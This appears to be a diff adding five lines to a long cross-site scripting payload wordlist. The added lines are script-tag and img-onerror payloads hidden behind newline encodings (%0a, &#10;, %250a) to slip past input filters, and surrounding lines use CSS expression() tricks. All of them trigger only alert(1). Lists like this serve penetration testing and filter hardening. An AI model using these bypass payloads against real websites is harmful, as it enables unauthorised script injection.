@@ -6611,3 +6611,8 @@ feed:data:text/html,&#x3c;script>alert('Top Page Location: '+document.location+'
 <div style=xss:expressio\00006e(alert(1))>
 <div style=xss:expressio\6e(alert(1))>
 <div style=xss:expressio&#x5c;6e(alert(1))>
+<script%0a>alert(1)</script%0a>
+&lt;script&#10;&gt;alert(1)&lt;/script&#10;&gt;
+<script%250a>alert(1)</script%250a>
+<img src=1 onerror=alert(1)%0a>
+%3Cscript%0a%3Ealert%281%29%3C%2Fscript%0a%3E
